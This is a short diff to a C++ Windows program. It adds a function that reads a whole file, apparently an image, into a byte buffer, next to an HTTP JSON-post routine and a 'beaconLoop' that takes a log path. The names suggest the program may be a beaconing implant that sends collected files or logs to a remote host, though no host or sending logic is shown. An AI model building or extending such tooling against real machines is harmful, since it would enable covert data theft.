@@ -99,6 +99,25 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
     return bResults == TRUE;
 }
 
+std::vector<BYTE> getRawBytes(const std::string filePath) {
+    std::ifstream file(filePath, std::ios::binary | std::ios::ate); // ate = at end (of file)
+    if (!file.is_open()) {
+        std::cerr << "Failed to open file " << filePath << std::endl;
+        return {};
+    }
+
+    std::streamsize fileSize = file.tellg();    // returns current byte offset from beginning of file (file size)
+    file.seekg(0, std::ios::beg);               // resets offset to beginning for subsequent file.read() to work 
+
+    std::vector<BYTE> jpgBuffer(fileSize); 
+    if (!file.read(reinterpret_cast<char*>(jpgBuffer.data()), fileSize)) {
+        std::cerr << "Failed to read file" << filePath << std::endl;
+        return {};
+    }
+
+    return jpgBuffer;
+}
+
 void beaconLoop(std::string logPath) {
     std::srand(static_cast<unsigned int>(std::time(nullptr)));
     while (true) {
